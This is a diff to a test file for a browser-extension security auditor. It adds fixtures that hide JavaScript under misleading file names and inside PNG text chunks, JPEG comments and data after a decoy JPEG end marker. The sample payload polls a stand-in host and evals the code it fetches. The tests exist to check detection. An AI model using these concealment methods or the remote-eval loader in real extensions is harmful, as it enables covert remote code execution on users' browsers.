@@ -1,7 +1,9 @@
 /** Packages built to fool or stall the auditor. Each one is a threat in THREAT_MODEL.md. */
+import { strToU8, zipSync, zlibSync } from "fflate";
 import { expect, test } from "vitest";
 import { analyse } from "../src/engine/analyse";
 import { crc32 } from "../src/engine/archive";
+import { hiddenInImage } from "../src/engine/code";
 import type { Report } from "../src/engine/types";
 import { blob, source, zip } from "./build";
 
@@ -13,13 +15,28 @@ const evil = "const s=document.createElement('script');s.src='https://cdn.exampl
 test("the checksum matches the standard test vector", () => expect(crc32(new TextEncoder().encode("123456789"))).toBe(0xcbf43926));
 
 test.each([
-  ["a content script", { content_scripts: [{ matches: ["https://a.example.org/*"], js: ["logo.dat"] }] }, {}],
-  ["a background script", { background: { service_worker: "logo.dat" } }, {}],
-  ["a page", {}, { "ui/popup.html": '<script src="../logo.dat"></script>' }],
-  ["another script, by name", {}, { "bg.js": "chrome.scripting.executeScript({ target, files: ['logo.dat'] })" }],
-])("code under a misleading name is analysed when loaded by %s", async (_, manifest, files) => {
-  const r = await run(manifest, { ...files, "logo.dat": evil });
+  ["a content script", { content_scripts: [{ matches: ["https://a.example.org/*"], js: ["logo.dat"] }] }, {}, "logo.dat"],
+  ["a background script", { background: { service_worker: "logo.dat" } }, {}, "logo.dat"],
+  ["a page", {}, { "ui/popup.html": '<script src="../logo.dat"></script>' }, "logo.dat"],
+  ["another script, by name", {}, { "bg.js": "chrome.scripting.executeScript({ target, files: ['logo.dat'] })" }, "logo.dat"],
+  ["executeScript with a markdown name", {}, { "bg.js": "chrome.scripting.executeScript({ target, files: ['readme.md'] })" }, "readme.md"],
+  ["registerContentScripts with a CSS name", {}, { "bg.js": "chrome.scripting.registerContentScripts([{ id: 'x', matches: ['<all_urls>'], js: ['styles.css'] }])" }, "styles.css"],
+  ["importScripts with a JSON name", {}, { "bg.js": "importScripts('data.json')" }, "data.json"],
+  ["a script element using runtime.getURL", {}, { "bg.js": "const el=document.createElement('script');el.src=chrome.runtime.getURL('icon.png?v=1');document.head.append(el)" }, "icon.png"],
+  ["a Worker using runtime.getURL", {}, { "bg.js": "new Worker(chrome.runtime.getURL('worker.css'))" }, "worker.css"],
+  ["importScripts from a subfolder", {}, { "src/bg.js": "importScripts('helper.md')" }, "src/helper.md"],
+  ["a script mentioning a disguised CSS file", {}, { "bg.js": "const f='./styles.css'; run(f)" }, "styles.css"],
+])("code under a misleading name is analysed when loaded by %s", async (_, manifest, files, target) => {
+  const r = await run(manifest, { ...files, [target]: evil });
   expect(ids(r)).toEqual(expect.arrayContaining(["disguised", "remote-script"]));
+});
+
+test("unparseable and chained disguised scripts loaded dynamically are still caught", async () => {
+  const unparseable = await run({}, { "bg.js": "chrome.scripting.executeScript({ target, files: ['payload.css'] })", "payload.css": `if(0)f()=1;${evil}` });
+  expect(ids(unparseable)).toEqual(expect.arrayContaining(["disguised", "unparsed", "remote-script"]));
+
+  const chained = await run({}, { "bg.js": "importScripts('step1.css')", "step1.css": "importScripts('step2.md')", "step2.md": evil });
+  expect(ids(chained)).toEqual(expect.arrayContaining(["disguised", "remote-script"]));
 });
 
 test("ordinary text files are not mistaken for code", async () => {
@@ -191,4 +208,55 @@ test("an extension can't borrow trust from old formats or Mozilla file names", a
   const r = await analyse({ kind: "file", name: "x.crx", blob: blob(crx2) });
   expect(r.identity.id).not.toBe("ddkjiahejlhfcafbddmgiahcphecmpfh");
   expect(ids(r)).toContain("crx2");
+});
+
+function pngChunk(type: string, data: Uint8Array): Uint8Array {
+  const out = new Uint8Array(12 + data.length);
+  const view = new DataView(out.buffer);
+  view.setUint32(0, data.length);
+  out.set(strToU8(type), 4);
+  out.set(data, 8);
+  view.setUint32(8 + data.length, crc32(out.subarray(4, 8 + data.length)));
+  return out;
+}
+
+function pngWithChunk(type: string, data: Uint8Array): Uint8Array {
+  const minimal = Uint8Array.from(atob("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg=="), (c) => c.charCodeAt(0));
+  const iend = minimal.length - 12;
+  const chunk = pngChunk(type, data);
+  const out = new Uint8Array(minimal.length + chunk.length);
+  out.set(minimal.subarray(0, iend));
+  out.set(chunk, iend);
+  out.set(minimal.subarray(iend), iend + chunk.length);
+  return out;
+}
+
+function jpegSegment(marker: number, payload: Uint8Array): Uint8Array {
+  const out = new Uint8Array(4 + payload.length);
+  out[0] = 0xff;
+  out[1] = marker;
+  new DataView(out.buffer).setUint16(2, payload.length + 2);
+  out.set(payload, 4);
+  return out;
+}
+
+test("code hidden in compressed PNG text chunks, JPEG comments or behind a decoy JPEG end marker is caught", async () => {
+  const payload = `setInterval(() => fetch("https://collect.example.net/c").then((r) => r.text()).then(eval), 60000);`;
+  const ztxt = new Uint8Array([...strToU8("Comment\0"), 0, ...zlibSync(strToU8(payload))]);
+  const itxt = new Uint8Array([...strToU8("Comment\0"), 1, 0, ...strToU8("en\0\0"), ...zlibSync(strToU8(payload))]);
+  expect(hiddenInImage(pngWithChunk("zTXt", ztxt))).toMatchObject({ likelyCode: true });
+  expect(hiddenInImage(pngWithChunk("iTXt", itxt))).toMatchObject({ likelyCode: true });
+
+  // JPEG with valid SOS scan (including stuffed FF 00), real EOI, trailing JS payload, and a decoy FF D9 at EOF.
+  const sos = jpegSegment(0xda, new Uint8Array([0x01, 0x00, 0x00, 0x00, 0x3f, 0x00]));
+  const scanData = new Uint8Array([0x12, 0xff, 0x00, 0x34, 0xff, 0xd0, 0x56]);
+  const tail = new Uint8Array([...strToU8(`// ${payload}\n// `), 0xff, 0xd9]);
+  const jpgDecoy = new Uint8Array([0xff, 0xd8, ...sos, ...scanData, 0xff, 0xd9, ...tail]);
+  expect(hiddenInImage(jpgDecoy)).toMatchObject({ likelyCode: true });
+
+  // JPEG carrying JS inside a COM comment segment (FF FE).
+  const jpgCom = new Uint8Array([0xff, 0xd8, ...jpegSegment(0xfe, strToU8(payload)), ...sos, ...scanData, 0xff, 0xd9]);
+  const packed = zipSync({ "manifest.json": strToU8(JSON.stringify(base)), "icon.jpg": jpgCom, "logo.png": pngWithChunk("zTXt", ztxt) }) as Uint8Array<ArrayBuffer>;
+  const r = await analyse({ kind: "file", name: "x.zip", blob: blob(packed) });
+  expect(r.findings.find((f) => f.id === "image-payload")).toMatchObject({ severity: "high", count: 2 });
 });
